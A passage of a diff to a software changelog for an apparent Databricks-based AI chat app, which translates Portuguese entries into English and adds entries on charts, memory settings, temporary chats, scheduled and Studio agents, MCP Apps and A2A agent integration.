+  in the three studios; an autosave failure stays on screen instead of vanishing in a toast. Writes
+  go out one at a time, in order (an old, slow request does not overwrite a newer edit), and
+  "Tentar de novo" saves the current state — never an old draft or a discarded AI preview.
+- **Undo slide deletion**: deleting asks for no confirmation and offers Undo; the offer lasts
+  30 min (also with the studio open) and survives a tab reload (sessionStorage), and
+  Undo writes the slide back. The offer applies only to content that this tab saved: if the deck
+  changes elsewhere (even without changing the slide count), it is dropped instead of overwriting
+  the newer version. `PATCH /api/decks/:id` now returns the deck as it was saved.
+- **Breadcrumb of the selected element** in the slide inspector.
+- **Spreadsheet chart preview** with the new types (scatter, histogram, heat map),
+  drawn by the same `ChartBlock` as the chat.
+- **Richer analysis in chat: pivot table, heatmap, scatter and histogram** (`server/analysis.js`,
+  `shared/chartValue.ts`): when a spreadsheet/CSV is attached, or when a tool such as Genie/Genie One returns rows,
+  the app now also prepares these four candidate types, computed from the real rows (sum by two dimensions, bins by
+  Sturges' rule, x/y pairs of two measures grouped by the first dimension). The new candidates come AFTER the
+  bar/pie/line ones, so the `candidate_N` ids that already existed do not change; the result is deterministic (same
+  file → same ids and numbers). No maps/geodata.
+- **Chart blocks for the new types in both modes** (`server/blocks.js`): `{"type":"chart","ref":"candidate_N"}`
+  resolves to pivot/heatmap/scatter/histogram with the axis/dimension labels, and the inline mode accepts
+  `chartType` `pivot`/`heatmap` (one series per column, empty cell = `null`), `scatter` (`{x, y}`) and
+  `histogram` (ready-made bins or raw `values`, which the server groups). The chart policy teaches the formats to
+  the model. In an inline pivot, a repeated row or column is SUMMED (the same rule as the analysis), never
+  overwritten; the histogram counts every value with finite edges across any range of finite doubles (from
+  ±Number.MAX_VALUE down to subnormals, falling back to fewer bins when the range is too narrow) and uses as many
+  decimal places as needed so that each bin has a distinct label (0.001–0.003…).
+- **Rendering with the token palette** (`ChartBlock.jsx`, new `PivotBlock.jsx`): the pivot table is a real table
+  (row/column headers, totals, a dash for an empty cell); the heatmap is an SVG grid on a ramp between two tokens
+  (`--surface-3` → `--chart-1`/`--info`) with the value in each cell and a lower→higher legend; the scatter
+  distinguishes groups by color AND shape; the histogram uses contiguous bars. "Ver dados" and the PNG work on the
+  new types (`chartExport.js` exports the heatmap SVG).
+- **New native charts in the .xlsx spreadsheet** (`server/xlsx-export.js`): `charts[].kind` accepts `scatter`
+  (`c:scatterChart` with xVal/yVal tied to the cells), `histogram` (bars with `gapWidth` 0) and `heatmap`
+  (native color scale through conditional formatting over the value cells).
+- **Analysis golden QA** (`scripts/analysis-qa.mjs`, in `npm run qa`): candidates from the reference CSV compared
+  with `scripts/fixtures/analysis-candidates.golden.json`, round-trip of modes 1 and 2, no literal color or
+  geodata in the renderers, and the .xlsx with the new types reopened and validated.
+- **CI with an ephemeral Lakebase branch** (`.github/workflows/lakebase-branch.yml`, `scripts/ci/lakebase-branch.sh`, `scripts/ci/pg-tls-proxy.mjs`): a workflow separate from `ci.yml` that creates a Lakebase branch `w3-1-<run>` (4 h TTL), a new database and the `ai_prism_app` role (NOSUPERUSER, NOBYPASSRLS), runs `migrate.mjs up`, the isolation (19) and RLS (16) suites, `down --to 0` and `up` again, and deletes the branch in a trap (plus an `always()` sweep). A role guard prints `current_user`/`rolsuper`/`rolbypassrls` and fails the job if any flag is true, so the RLS suite never passes silently with a role that ignores the policies. Deletion refuses any path with `production`. Without the `LAKEBASE_CI_*` secrets the job is skipped with a warning and stays green. Guard tests in `tests/lakebaseBranchScript.test.mjs`; runbook in `docs/operations.md` §5 and `CONTRIBUTING.md`.
+- **Projects screen** (`client/src/components/projects/**`, route `#/projects[/:id]`). Gives a UI to the projects
+  API that already existed: create, rename and delete (the confirmation appears once and says the chats are
+  deleted along with it); members (people and groups) with viewer, manager and owner roles; instructions with a
+  character counter against the limit the server reports in `GET /api/projects`; files with the state of each one
+  (in context, partial or out of context by budget) coming from the files API, and size and type refusal
+  before upload. No control appears for a role that cannot use it, and a 403 refusal says which role is
+  needed and what to do, then reads the project again (the role may have changed).
+- **Sidebar and history**: a project's chats sit under its name, with "nova conversa no
+  projeto" e "mover para projeto"
+  (temporary chats do not have this action). The history tags the chat with the project.
+- **Shared chat**: each user message shows who sent it (`sent_by`), and "<nome> está
+  respondendo…" appears while
+  another member has a turn in progress (`busy.by`); it goes away when the server says it finished or stops
+  responding. A viewer does not see edit or regenerate. Texts in en, pt-BR and es (new `projects` domain), with
+  the projects section of the user guide in the three languages.
+- **Localized `artifact_read_only` error** (`client/src/lib/errors.js`, `appError.readOnly` catalog in en, pt-BR and
+  es): when a member tries to change another person's artifact in a project chat (403), the message
+  says they can view and export, but not change, and what to do.
+- **Teammates' chats in the sidebar and files error** (PR #118 QA): `GET /api/sessions` lists only the
+  user's own chats, so the ones other members created in a shared project did not appear.
+  The sidebar now reads `GET /api/projects/:id/sessions` for each project (up to 20, once per list change,
+  with no timer), groups everything under the project and tags the author ("de <e-mail>"); on other people's chats
+  there is no rename, delete or move. A failure to read a project's files now shows an error with "Tentar de novo",
+  instead of "Nenhum arquivo ainda".
+- **Memory in Settings**: in Settings → Preferences there is a **Memory** section that lists
+  what AI Prism remembers about you, with each entry's category. You can add, edit
+  and delete entries; the messages for duplicate (409), limit of 200 (409) and invalid text (400)
+  appear on the row itself, in Portuguese, English and Spanish, saying what to do. **Include
+  sensitive topics** is per entry: health, politics, religion and personal finances can only be chosen
+  with it on, and only then is the entry used in responses. **Forget everything** asks once
+  (focus trapped in the dialog, Esc cancels, no double submit) and shows how many entries were deleted.
+  If the entry was deleted elsewhere (404), the list is reloaded instead of going stale.
+- **Memory-on notice**: memory stays on by default and the section says so, with what is
+  remembered and where an administrator turns it off. When the organization turns it off (403 `memory_disabled`),
+  the user sees "Sua organização desativou a memória", with no list, and can still forget everything; a
+  load failure appears as an error with "Tentar de novo", never as an empty list.
+- **Memory switch in organization Tools**: the administrator turns
+  `app_tool_policy.memory` on or off (no row = on). The saved state reappears after a reload, and,
+  if saving fails, the switch returns to its previous state and the error is shown on the card.
+- User guide (en, pt-BR, es): new subsection "Gerenciar sua memória".
+- **Telemetry dashboard and alerts (OpenTelemetry)**: `dashboards/build.py` generates `dashboards/ai-telemetry.lvdash.json` ("AI Prism — Telemetry") on top of the Unity Catalog `otel_spans` tables for a `catalog.schema` (`--check` fails if the file is stale). A Telemetry tab (requests, 5xx, turns, gateway calls, routes, models, tools with p95) and a "Falhas e trace" tab (failures from the last 7 days with `trace_id` and a filter that lists every span of the trace).
+- **SQL alerts A2 and A7 in the bundle** (`databricks.yml`): A2 = more than 5% of 5xx/302/401 responses on `/api/*` in 10 min; A7 = more than 10% of `chat.turn` turns in `error` in 30 min (SLO S4). Each returns `last_failing_trace_id`. They are created paused (`telemetry_alerts_pause`); variables `telemetry_catalog`/`telemetry_schema`.
+- **`scripts/telemetry/enable.sh`**: turns on telemetry export to Unity Catalog for ONE named app. It requires `--profile` and `--app`, refuses `ai-prism`, validates identifiers and does not print secrets. It reads the app first and merges, because `databricks apps update --json` replaces the whole spec (resources and scopes were being lost).
+- **Temporary chats.** In the composer's **+** menu, **Temporary chat** opens a conversation that leaves no
+  trace: it generates no embeddings or message index, teaches nothing to memory, never appears in (vector)
+  search or in History, and is deleted when the user leaves (new chat, another chat or closing the
+  tab). If the tab dies before the delete arrives, a sweep deletes the chat after 24 h without activity, with
+  retention on or off. The sidebar and the chat header show a padlock and **Temporary**
+  (pt-BR, en, es). The `chat_sessions.ephemeral` flag is only set at creation and never changes; a temporary chat
+  cannot join a project (400 `ephemeral_in_project`). The admin sees only a count of temporary chats
+  started (`GET /api/admin/ephemeral-chats`), with no id, title, user or content. Migration `0011`
+  (column, immutability trigger, sweep rule in the `aipr_*` policies and an INSERT policy on the
+  audit for the count row only). Docs in EN, pt-BR and es.
+- **Reasoning effort per message** in the model selector: **Default**, **Low**, **Medium** or **High**,
+  only for the models the AI Gateway actually accepts (16 catalog models, defined from a
+  live probe: `scripts/probe/reasoning-effort.mjs`, documented in `docs/operations.md` §6.9). The
+  `reasoning_effort` field applies to `/api/chat`, `/continue` and `/regenerate`; an invalid value returns
+  400 `invalid_reasoning_effort` with a message in the interface language, and a value for a model without the
+  flag is dropped without error. With **Default**, the body sent to the gateway is identical to before. The
+  effort never reaches the intent classifier, the title or image generation.
+- **Data model for scheduled agents (part 1 of 6).** Migration `0015_agents` creates the `agents` and `agent_runs` tables
+  with row-level security (owner, admin and the scheduler identity, which reads only approved agents and no other table).
+  Approval is enforced by the database itself: any change to the definition of an approved or pending agent returns it to
+  draft, off; the approval columns only change with admin permission; and turning on an agent without a valid approval
+  fails in the database. Also included are definition validation (limits, tools, catalog model, MCP only of the
+  `databricks` class, nothing more frequent than hourly), next-run computation by IANA time zone (with daylight saving
+  rules) and the data layer with the admin's decision recorded together with the audit trail in the same transaction.
+  Nothing runs yet: there are no routes, scheduler or interface, and the feature stays off (ADR 0017).
+- **Core of browserless execution for scheduled agents (part 2 of 6).** An approved agent can now run a chat turn with
+  nobody at the keyboard: the model and tools run as the app's service principal, data goes through the owner's row-level
+  security identity and the cost lands in the owner's usage meter with `kind = 'scheduled'` (and, at the gateway,
+  `usage_context` with the run type and the agent and run ids, never an email). The run re-reads the approval, checks the
+  model and tools against today's policy and catalog, and only offers the model what the agent listed: no Python, no
+  personal connections of the owner, no memories, authored skills or history retrieval. Any personal MCP connection is
+  refused with `sp_no_user_credentials`. A timeout, the cost cap or a shutdown interrupts the turn, records the spend in
+  the meter and the partial response with a notice; the result stores only codes, never message text. The three turn
+  routes do not change. Nothing triggers the run yet: the scheduler and routes come in the next parts, and the feature
+  stays off.
+- **Scheduler for scheduled agents (part 3 of 6).** Each app instance now has a clock that, when
+  `AGENTS_ENABLED=1` and the administrator turns the feature on, picks up the approved agents that are due and runs
+  each occurrence exactly once, even with several replicas (or the old and new container during a deploy): the
+  database decides, with a transaction-level advisory lock and a unique key per agent and time. Each run
+  holds a 120 s lease renewed every 30 s; if the process dies, the next pass of any
+  instance marks the run as `failed` with `lease_expired` and it never runs again. An occurrence missed
+  by more than 60 min becomes a `skipped/missed` row and the schedule continues from now; missed by less, it runs
+  once. Permanent codes turn the schedule off immediately; three transient failures in a row also do; one success
+  resets the count. Everything stores only codes and ids, never message text. The scheduler does not exist without
+  `AGENTS_ENABLED=1` (no timer and no database query) and the feature remains off by default. Routes and
+  screen come in the next parts.
+- **Scheduled agent routes and the administrator approval API (part 4 of 6).** The owner creates, edits, submits
+  for approval, activates, deactivates and runs now their own agents (`/api/agents`); the administrator lists the review
+  queue, approves, rejects and revokes, and adjusts the agents' settings (`/api/admin/agents`). All
+  routes respond `404 agents_disabled` until the operator sets `AGENTS_ENABLED=1` (except the status). Access
+  is owner-only: another person's agent responds `404`, the same as an id that does not exist. Editing with a stale
+  `revision` responds `409`; editing what was approved returns the agent to draft, turned off. Activating requires an
+  approved agent, within its validity and with the setting on, and computes the next run; "executar agora"
+  responds `409 busy` while a run is active. Approving with an outdated hash responds `409` and writes
+  nothing; each decision and each settings change writes an audit row. The new page
+  `docs/agents.md` (with Portuguese and Spanish versions) explains as whom an unsupervised run acts and
+  what data it reaches: `genie_one` and the MCP tools of the `databricks` class read with the service
+  principal's permissions, not the owner's. There is no interface or scheduler yet, and the feature remains off.
+- **Scheduled agents interface** (W4-4e). When the operator turns on `AGENTS_ENABLED=1` and the administrator allows
+  agents, the **Agents** entry appears in the sidebar (`#/agents`) and, for administrators, the **Agents** tab in
+  Settings. Without that, none of this exists on screen: the state comes from `GET /api/agents/status` and, if the call fails,
+  the interface assumes "desligado". Whoever creates the agent chooses name, prompt, model, tools and schedule; instructions,
+  reasoning effort and result language are under "Avançado". The list shows the state as text (draft,
+  awaiting approval, approved, scheduled, rejected, revoked) and allows sending for approval, turning the
+  schedule on or off, running now, and opening the history, where each run leads to the chat it wrote. Editing the
+  definition of an approved or pending agent warns, before saving, that the approval will be voided. The tool
+  picker only offers what runs with nobody present: web search, image, deck, spreadsheet, document, Genie One and
+  Databricks-managed catalog MCP services, for every owner (admin or not), coming from `GET /api/agents/tool-options`;
+  personal, shared or unverified connections never appear, and neither does a group that organization policy turned off. The administrator
+  tab shows the approval queue with each tool's identity ("roda como o app; dados visíveis ao
+  service principal do app"), the diff against the last approved version seen in the session, approve, reject (with a
+  reason), revoke, and the agents configuration. Every error is shown by code, through the language catalogs, never by the
+  server's text.
+- **`GET /api/agents/tool-options`** (read-only, owner). Lists the admitted tool types (with organization policy
+  applied, by the same admission rules as execution) and only the catalog services of class `databricks`. A failure reading the
+  catalog or the policy answers 500 `internal_error`, with no partial list.
+- **`POST /api/agents/schedule-preview`** (read-only). Returns the description of a schedule and its next three
+  occurrences, computed by the same functions as the scheduler. The browser only formats those instants in the chosen time zone
+  (default: the browser's) and does no schedule or time zone math. Same guards as the other agent routes
+  (404 `agents_disabled` with the feature off, authentication, CSRF, body limit); it neither reads nor writes rows.
+- **MCP Apps: interactive interfaces of MCP tools inside the chat.** When an MCP tool the model called declares an
+  interface resource (`_meta.ui.resourceUri`), the chat shows, under the response, the "Abrir app" button with the
+  domains the app can contact. Opening it loads the tool's own interface in an isolated frame (`sandbox="allow-scripts
+  allow-forms"`, opaque origin) served by `GET /api/mcp-apps/view/:toolCallId` with its own CSP in the header, built
+  only from the domains the server declared: the app reaches neither the page, the cookies nor this application's API.
+  The tool calls the app makes go through the same rules as a model call (credential class, organization tool policy,
+  hidden service, the requester's token) and ask for confirmation with the full arguments; the app's "mensagem" only
+  fills the composer, without sending. At most 4 apps per response, 3 open per page, resource of up to 1 MiB; an
+  app-only tool is never offered to the model. Migration `0016_tool_call_ui_resource` (column
+  `chat_tool_calls.ui_resource`). The feature ships **off**: the administrator turns it on in Settings → Tools and the
+  operator can force it off with `MCP_APPS_DISABLED=1`. New client dependency `@modelcontextprotocol/ext-apps` pinned
+  to `1.7.5` (ADR 0019). Verification against the real gateway has not been done yet. A CSP policy longer than 4096
+  characters is refused at capture (the plain tool result remains, code `csp_too_long`), never shortened; and errors
+  from an app's tool calls are logged as a code only.
 - Database layer for Studio agents: private by default, shared with named users or groups as editor or run-only, immutable published versions, per-runner run history, and admin-approved sharing with every workspace or account user (migrations 0043 and 0044).
-- **Cliente A2A: agentes externos no catálogo e no chat (agentes, T10).** Um administrador cadastra um agente A2A 1.0 pela URL do
-  cartão em Configurações → Agentes (`/api/admin/agent-catalog`: cadastrar, verificar, ligar e desligar, remover; tudo auditado como
-  `agent_catalog.*`). O cartão é lido **sem nenhuma credencial**, só do próprio host e sem seguir redirecionamentos; o cadastro
-  nasce desligado. O agente liga-se ao chat como uma ferramenta `agent`: resposta em streaming (SSE) ou `SendMessage` com consulta
-  da tarefa, `CancelTask` ao parar, e o `contextId` da conversa guardado por chat e agente. O token do Databricks só vai a hosts deste workspace; um agente em outro host usa uma credencial do app: o cadastro guarda só a
-  referência de um segredo do Unity Catalog (`catalogo.esquema.segredo`), que o service principal do app lê na hora da chamada
-  (cache curto em memória, `A2A_SECRET_TTL_MS`, padrão 5 minutos; nunca gravado nem exibido). O acesso se controla no Unity
-  Catalog: o cartão mostra o `GRANT` a executar quando o app não consegue ler o segredo. O agente mostra o selo "Executa como o
-  app". O cartão de administração fica em Configurações → Ferramentas, independente do recurso de agentes agendados. O texto devolvido é limitado a 20.000 caracteres e marcado como
-  externo e não confiável; os logs trazem só um código. Textos em português, inglês e espanhol.
-- **Login por usuário em agentes A2A (`oauth2-user`, agentes, T11).** Um agente A2A pode usar a conta de cada pessoa em vez de uma
-  credencial do app. O administrador cadastra o provedor de login em Configurações → Agentes → Provedores de login (OAuth)
-  (`/api/admin/a2a-oauth-providers`, auditado como `a2a_oauth_provider.upsert` e `.delete`): endereços de autorização e de token, ID do
-  cliente, escopos e os endereços que podem receber o token (`hostPatterns`). Um segredo do cliente, se o provedor exigir, é só uma
-  referência do Unity Catalog (`catalogo.esquema.segredo`); o valor nunca é digitado, gravado nem devolvido. O cadastro do agente
-  exige um provedor que exista e cujos endereços incluam o do próprio agente.
-- **Cartão "Autorizar" no chat e "Minhas conexões" nas configurações.** Quando o agente responde `auth_required`, a mensagem mostra um
-  cartão com o provedor e o motivo; Autorizar abre o provedor em outra janela e, ao voltar, "Tentar novamente" refaz o turno pelo mesmo
-  caminho do Retry. Em Configurações → MCP, "Minhas conexões" lista cada provedor, mostra se a pessoa está conectada e permite
-  Conectar, Reconectar e Desconectar (apaga os tokens dela). Textos em português, inglês e espanhol.
-- A chave que cifra os tokens (`A2A_TOKEN_ENC_KEY`, 32 bytes em base64) vem de um segredo do app; veja
-  `bundle/optional/a2a-token-key-secret.yml.example` e o bloco novo em `app.yaml`. O endereço de retorno do provedor é o
-  `DATABRICKS_APP_URL` do app (ou `A2A_OAUTH_REDIRECT_BASE`), e aparece na tela do administrador para ser cadastrado no provedor.
-- **Documentação dos agentes e ADRs 0020 a 0025 (agentes, T13).** `docs/agents.md` (e as versões em português e espanhol)
-  foi reescrita para o que foi entregue: o catálogo unificado com as três origens (Studio, A2A e Unity Gateway) e o selo de
-  origem, o Agent Studio (versões imutáveis, painel de execução, nós de aprovação), o compartilhamento por papel e por
-  pedido aprovado por um administrador (sem autoaprovação), os agentes A2A com as três estratégias de credencial
-  (`databricks-obo`, `oauth2-user`, `app-credential`) e os passos de configuração, incluindo o `GRANT` do segredo no Unity
-  Catalog, os agentes do Unity Gateway e a mudança dos agentes agendados para `#/schedules`. Os ADRs registram o catálogo
-  único, os grafos versionados compartilhados por papel, as execuções que agem como quem as inicia, as credenciais A2A (D112 e
-  as regras de renovação do `oauth2-user`), os agentes Unity e o relógio único da execução. O `CONTRIBUTORS.md` credita as
-  ideias de jcsn13.
+- **A2A client: external agents in the catalog and in chat (agents, T10).** An administrator registers an A2A 1.0 agent by its card
+  URL in Settings → Agents (`/api/admin/agent-catalog`: register, verify, turn on and off, remove; all audited as
+  `agent_catalog.*`). The card is read **without any credential**, only from its own host and without following redirects; the registration
+  starts turned off. The agent is attached to chat as an `agent` tool: streaming (SSE) response or `SendMessage` with task
+  polling, `CancelTask` on stop, and the conversation's `contextId` stored per chat and agent. The Databricks token only goes to hosts of this workspace; an agent on another host uses an app credential: the registration stores only the
+  reference to a Unity Catalog secret (`catalogo.esquema.segredo`), which the app's service principal reads at call time
+  (short in-memory cache, `A2A_SECRET_TTL_MS`, default 5 minutes; never stored or displayed). Access is controlled in Unity
+  Catalog: the card shows the `GRANT` to run when the app cannot read the secret. The agent shows the "Executa como o
+  app" badge. The administration card is in Settings → Tools, independent of the scheduled agents feature. The returned text is limited to 20,000 characters and marked as
+  external and untrusted; the logs carry only a code. Text in Portuguese, English and Spanish.
+- **Per-user login for A2A agents (`oauth2-user`, agents, T11).** An A2A agent can use each person's own account instead of an
+  app credential. The administrator registers the login provider in Settings → Agents → Login providers (OAuth)
+  (`/api/admin/a2a-oauth-providers`, audited as `a2a_oauth_provider.upsert` and `.delete`): authorization and token endpoints,
+  client ID, scopes, and the addresses allowed to receive the token (`hostPatterns`). A client secret, if the provider requires
+  one, is only a Unity Catalog reference (`catalogo.esquema.segredo`); the value is never typed, stored or returned. Registering the
+  agent requires a provider that exists and whose addresses include the agent's own address.
+- **"Autorizar" card in the chat and "Minhas conexões" in the settings.** When the agent replies `auth_required`, the message shows a
+  card with the provider and the reason; Authorize opens the provider in another window and, on return, "Tentar novamente" redoes the turn
+  through the same path as Retry. In Settings → MCP, "Minhas conexões" lists each provider, shows whether the person is connected and
+  allows Connect, Reconnect and Disconnect (which deletes their tokens). Texts in Portuguese, English and Spanish.
+- The key that encrypts the tokens (`A2A_TOKEN_ENC_KEY`, 32 bytes in base64) comes from an app secret; see
+  `bundle/optional/a2a-token-key-secret.yml.example` and the new block in `app.yaml`. The provider's return address is the app's
+  `DATABRICKS_APP_URL` (or `A2A_OAUTH_REDIRECT_BASE`), and it is shown on the administrator screen so it can be registered with the provider.
+- **Agents documentation and ADRs 0020 to 0025 (agents, T13).** `docs/agents.md` (and the Portuguese and Spanish versions)
+  was rewritten to match what was delivered: the unified catalog with its three origins (Studio, A2A and Unity Gateway) and the origin
+  badge, the Agent Studio (immutable versions, run panel, approval nodes), sharing by role and by
+  request approved by an administrator (no self-approval), A2A agents with the three credential strategies
+  (`databricks-obo`, `oauth2-user`, `app-credential`) and the setup steps, including the secret's `GRANT` in Unity
+  Catalog, Unity Gateway agents and the move of scheduled agents to `#/schedules`. The ADRs record the single
+  catalog, versioned graphs shared by role, runs that act as whoever starts them, A2A credentials (D112 and
+  the `oauth2-user` renewal rules), Unity agents and the single run clock. `CONTRIBUTORS.md` credits the
+  ideas of jcsn13.
 - Database layer for the Agents tab catalog: an admin-curated catalog of A2A and Unity Gateway agents (everyone reads, an admin writes, new entries start off), each user's per-agent access state, the A2A conversation ids of a chat, and per-user OAuth tokens for agents that need them (migration 0045).
 - The runtime behind Studio agents: the graph schema and node catalog (trigger, llm, agent, if, merge, approval and two outputs), `validateGraph` per trigger, and `runGraph` with step, time, concurrency and output caps. The agent node runs the chat tool loop with the invoker's own token and policy, never offers another agent (depth 1) and withholds outward sends until an approval node is approved. Run time is metered by one clock: node and run time limits count active time only, time spent waiting for an approval has its own budget (300 s) and count (20), and the caller's wall limit is never paused. No routes or screens use it yet.
-- **Rotas do Agent Studio, fila de aprovação de compartilhamentos amplos e sino de notificações (agentes, T4).** Novas rotas
-  `/api/studio-agents/*` (criar, editar, versões, publicar, duplicar, membros, pedidos de compartilhamento com o workspace ou a
-  conta), `/api/studio-agent-runs/*` e a execução em SSE (`run.start`, `step.start`, `step.end`, `token`, `awaiting_approval`,
-  `run.end`), com aprovação e cancelamento só pelo próprio executor. A fila de aprovação fica em
-  `/api/admin/agent-share-requests/*` (aprovar com o hash revisado, rejeitar e revogar com motivo, auditado; o dono não aprova o
-  próprio pedido) e as notificações em `/api/notifications`. Quem não tem acesso a um agente recebe o mesmo 404 de um id que não
-  existe. Cada execução usa a identidade e o token de quem executa, relógio monotônico e o teto de tempo das configurações; os
-  gastos entram no taxímetro como `studio_agent`. Os avisos de fim de execução (`approval_timeout`, `approval_cap`,
-  `run_deadline`, entre outros) saem em português, inglês e espanhol. Os interruptores `agent_studio_enabled` e
-  `agent_broad_share_enabled` desligam as rotas (404 `agents_disabled`).
-- **Descompartilhar um agente do Studio aprovado**: o criador encerra sozinho o compartilhamento
-  amplo (workspace ou conta) que um admin aprovou, com `DELETE /api/studio-agents/:id/broad-share-requests/:rid`
-  (antes respondia 409 `not_pending`). O pedido vai para `withdrawn`, o acesso termina na hora,
-  a auditoria `agent.share.unshare` é gravada pelo banco na mesma transação e ninguém é notificado.
-  Pedidos rejeitados, retirados ou revogados continuam 409.
-- **Tempos por etapa guardados na execução**: `studio_agent_runs.steps` passa a guardar `activeMs`
-  e `waitMs` de cada etapa (inteiros não negativos), além de `node`, `status`, `ms` e `code`.
-- **Agentes como ferramentas do chat**: o chat chama um agente do Studio por tool call ou por `@`. `@` no
-  campo de mensagem lista os agentes que a pessoa pode executar e insere um chip (estado, não texto); o
-  servidor oferece ao modelo, só naquele turno, a ferramenta de cada agente mencionado (até 8 por turno,
-  mencionados primeiro). A mesma ferramenta é oferecida nos três caminhos do turno (chat, continuar e
-  regenerar) e na execução sem supervisão.
-- `GET /api/agent-catalog` (`?source=`, `?q=`) devolve os cartões dos agentes executáveis pelo chamador,
-  escopados no app pelo dono e pelos compartilhamentos; `server/agents/sources.ts` é o encaixe das fontes
-  (Studio agora; Unity e A2A plugam o mesmo adaptador).
-- A chamada roda o agente com a identidade de quem chamou, o relógio monotônico e o tempo que resta do
-  turno (`wallBudgetMs`); o resultado volta marcado como dado não confiável, limitado a 60.000 caracteres,
-  e o uso é registrado como `studio_agent` só durante a chamada. Dentro de uma execução de agente o
-  grupo `agents` nunca é oferecido (profundidade 1). Um pedido de aprovação dentro da chamada é recusado.
-- Política da organização: o grupo `agents` (e `agents.studio`, `agents.a2a`, `agents.unity`) liga e
-  desliga os agentes como ferramentas; novo cartão em Configurações → Administração → Ferramentas.
-- `tool_choice`: com uma única menção, o turno força a ferramenta na primeira rodada se o modelo tem a flag
-  `toolChoice` no catálogo; sem a flag, uma diretiva de sistema pede o uso da ferramenta.
-- Seção **Agentes** no seletor de ferramentas (desligados por padrão) e textos em pt, en e es.
+- **Agent Studio routes, approval queue for broad shares and notification bell (agents, T4).** New routes
+  `/api/studio-agents/*` (create, edit, versions, publish, duplicate, members, share requests with the workspace or the
+  account), `/api/studio-agent-runs/*` and SSE execution (`run.start`, `step.start`, `step.end`, `token`, `awaiting_approval`,
+  `run.end`), with approval and cancellation only by the executor themself. The approval queue lives at
+  `/api/admin/agent-share-requests/*` (approve with the reviewed hash, reject and revoke with a reason, audited; the owner does not approve their
+  own request) and notifications at `/api/notifications`. Anyone without access to an agent gets the same 404 as for an id that does not
+  exist. Each run uses the identity and token of whoever runs it, a monotonic clock and the time ceiling from the settings; the
+  spend enters the meter as `studio_agent`. The end-of-run notices (`approval_timeout`, `approval_cap`,
+  `run_deadline`, among others) are emitted in Portuguese, English and Spanish. The `agent_studio_enabled` and
+  `agent_broad_share_enabled` switches turn the routes off (404 `agents_disabled`).
+- **Unshare an approved Studio agent**: the creator ends on their own the broad sharing
+  (workspace or account) that an admin approved, with `DELETE /api/studio-agents/:id/broad-share-requests/:rid`
+  (before, it answered 409 `not_pending`). The request goes to `withdrawn`, access ends immediately,
+  the `agent.share.unshare` audit is written by the database in the same transaction and nobody is notified.
+  Rejected, withdrawn or revoked requests are still 409.
+- **Per-step timings stored in the run**: `studio_agent_runs.steps` now stores `activeMs`
+  and `waitMs` for each step (non-negative integers), in addition to `node`, `status`, `ms` and `code`.
+- **Agents as chat tools**: the chat calls a Studio agent by tool call or by `@`. `@` in the message
+  field lists the agents the person can run and inserts a chip (state, not text); the
+  server offers the model, only in that turn, the tool of each mentioned agent (up to 8 per turn,
+  mentioned first). The same tool is offered on the three turn paths (chat, continue and
+  regenerate) and in unattended execution.
+- `GET /api/agent-catalog` (`?source=`, `?q=`) returns the cards of the agents the caller can run,
+  scoped in the app by owner and shares; `server/agents/sources.ts` is the source socket
+  (Studio now; Unity and A2A plug into the same adapter).
+- The call runs the agent with the caller's identity, the monotonic clock and the time left in the
+  turn (`wallBudgetMs`); the result comes back marked as untrusted data, limited to 60,000 characters,
+  and usage is recorded as `studio_agent` only during the call. Inside an agent run the
+  `agents` group is never offered (depth 1). An approval request inside the call is refused.
+- Organization policy: the `agents` group (and `agents.studio`, `agents.a2a`, `agents.unity`) turns
+  agents as tools on and off; new card in Settings → Administration → Tools.
+- `tool_choice`: with a single mention, the turn forces the tool on the first round if the model has the
+  `toolChoice` flag in the catalog; without the flag, a system directive asks for the tool to be used.
+- **Agents** section in the tool picker (off by default) and texts in pt, en and es.
 
-- Interruptor global `agents_catalog_enabled`: desligado, `GET /api/agent-catalog` responde `404 agents_disabled` e o registro de fontes não lista, não resolve e não executa agentes (inclusive referências antigas `agent:<key>` de um turno iniciado antes da troca), nos três caminhos do turno e na execução sem supervisão.
-- O interruptor `agents_catalog_enabled` falha fechado: se a leitura da configuração falhar, o catálogo e as ferramentas de agente ficam desligados (mesma resposta `agents_disabled`), e os logs do código de agentes registram só um código de erro e ids, nunca o texto da exceção.
-- **Aba Agentes** (`#/agents`): uma lista só com os agentes que a pessoa pode usar, de qualquer origem. O selo de
-  origem (Studio, A2A, Unity Gateway) é a única diferença entre eles. Filtros Todos, Meus, Compartilhados
-  comigo, Unity Gateway e A2A, busca por nome ou descrição e um painel de detalhes com "Usar no chat", que abre
-  um chat novo com o chip `@` do agente já no campo de mensagem. Unity Gateway e A2A mostram um estado vazio
-  claro enquanto não houver agentes dessas origens; uma origem que não respondeu é dita, sem esconder as outras.
-  Quando o administrador desliga os agentes, a aba diz isso. Textos em português, inglês e espanhol.
-- "Criar agente" abre a entrada do Agent Studio (`#/agents/new`), que por ora avisa que o Studio ainda não está
-  disponível nesta versão.
-- **Agent Studio** (`#/agents/studio/:id`): o editor visual de agentes. Paleta de nós (gatilho, modelo, agente com
-  ferramentas, condição, unir, aprovação, resposta e artefato), canvas com conexões, e um inspetor gerado a partir
-  do catálogo de nós do servidor. Os erros de validação aparecem no próprio nó, em vermelho e com texto. Dá para
-  executar o agente vendo cada passo ao vivo (com o tempo trabalhando e o tempo aguardando), responder ao pedido de
-  aprovação, salvar o rascunho, publicar versões e carregar uma versão antiga como rascunho. Se outra pessoa salvou
-  antes, o Studio oferece "Recarregar e reaplicar", que traz a versão dela e põe as suas mudanças por cima. A paleta
-  e o inspetor funcionam só com o teclado (inclusive para conectar nós) e há um tour guiado, que pode ser pulado e
-  refeito pelo botão "Tour". Textos em português, inglês e espanhol; o Studio é carregado em um bloco próprio.
-- "Criar agente" agora pede o nome e abre o Studio do agente novo; o painel de detalhes de um agente do Studio
-  ganha "Editar no Studio" para quem é dono ou editor.
-- **Compartilhamento de agentes no Studio.** Quem criou o agente o compartilha com pessoas e grupos como editor ou usuário, pede o compartilhamento com todo o workspace ou toda a conta (um administrador aprova ou rejeita com motivo) e pode retirar o pedido ou parar de compartilhar o que já foi aprovado. Um membro usuário lê a versão publicada e a duplica.
-- **Fila de compartilhamentos amplos em Configurações → Admin → Agentes**, com os conectores e a definição somente leitura da versão; aprovar envia o hash da versão revisada. O sino na barra lateral avisa quem criou o agente da decisão, com o motivo e o nome do agente.
-- `PUT /api/studio-agents/:id/members` aponta cada linha recusada (`errors: [{ index, kind, principal, code }]`), e o diálogo marca a linha; o que a pessoa altera enquanto o salvamento está em andamento não é mais sobrescrito pela resposta.
-- **Agentes do Databricks (Model Serving) entram no catálogo de agentes.** Os endpoints de agente que o próprio usuário
-  enxerga aparecem como cartões e podem ser chamados no chat com `@`, sempre com a identidade dele (a permissão
